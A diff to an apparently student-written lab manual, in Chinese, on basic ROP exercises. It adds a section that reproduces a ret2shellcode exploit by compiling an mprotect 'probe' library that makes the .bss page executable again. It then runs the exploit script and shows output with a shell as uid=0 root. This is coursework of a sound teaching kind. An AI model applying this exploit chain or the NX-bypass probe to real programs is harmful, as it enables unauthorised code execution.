@@ -2,6 +2,8 @@
 
 本手册记录 5 道基础 ROP 题从环境检查到拿到 shell 的逐条命令、实际输出摘要与注意事项。所有命令均在 WSL Ubuntu 22.04 中真实执行过，完整日志见 `assets/`。
 
+> 路径说明：本手册中的绝对路径基于开发工作目录 `/mnt/f/软件系统与安全/_exp2_work/2a_basic`；在提交包内复现时，请将其替换为 `.../陶四能_202618015059011_ex2A_src/basic_rop`。
+
 ## 一、环境要求
 
 | 项目 | 要求 | 本实验实际 |
@@ -277,5 +279,30 @@ PWNED
 3. **pwntools 显示 `[x]` 起始/接收信息**：这是 `context.log_level='info'` 的 hexdump 级日志，属正常输出，不影响结果。
 4. **gdb 批处理里 `$eip` 被 shell 提前展开**：包含 `$` 的 `-ex` 参数要用单引号。
 5. **栈地址含 `0x0a`**：`gets` 读到 `0x0a` 会当换行截断，exp 中检测后重开进程（本实验未遇到，但已做防护）。
-6. **ret2shellcode 原方案报 SIGSEGV**：不是 exp 写错，而是新内核 NX 使 `.bss` 不可执行，属环境差异；正确做法见 7.2 的等价方案。
+6. **ret2shellcode 原方案报 SIGSEGV**：不是 exp 写错，而是新内核不再把可读写数据页自动映射为可执行（旧内核 `READ_IMPLIES_EXEC` 语义已收紧），属环境差异。用 `probe/probe_bss_exec.c` 恢复页可执行语义后原方案可原样复现；也可使用可执行栈等价方案（见下节）。
 7. **core dump 不可用**：本机 `core_pattern` 为 `|/wsl-capture-crash ...`，不落盘 core 文件，所以偏移分析统一用 gdb 批处理，而不是分析 core。
+
+
+## 十、ret2shellcode 原方案复现（恢复数据页可执行语义）
+
+```bash
+# 1) 编译 mprotect 探针
+gcc -m32 -shared -fPIC -O2 -o src/probe/libbss_exec.so src/probe/probe_bss_exec.c
+# 2) 原题方案：shellcode -> strncpy 到 .bss 的 buf2 -> ret 0x804a080
+python3 src/exp/ret2shellcode_literal_exp.py
+```
+
+实测输出（完整日志 `assets/run_ret2shellcode_literal.log`）：
+
+```text
+$ python3 src/exp/ret2shellcode_literal_exp.py
+[*] 原题方案：shellcode(44 B) -> .bss buf2=0x804a080 -> ret buf2
+[probe] 0x804a000-0x804b000 -> rwxp (executable data page restored)
+No system for you this time !!!
+bye bye ~uid=0(root) gid=0(root) groups=0(root)
+PWNED_LITERAL
+[+] ret2shellcode 原方案（buf2 可执行）拿到 shell：True
+[exit code: 0]
+```
+
+要点：探针只在进程启动时恢复 `buf2` 所在页的执行权限（模拟旧内核“可读页自动可执行”的语义），不修改题目二进制、不修改 payload；因此原题利用链（`gets` 溢出 → `strncpy` 写入 `buf2` → `ret` 到 `buf2` 执行 shellcode）被完整复现。
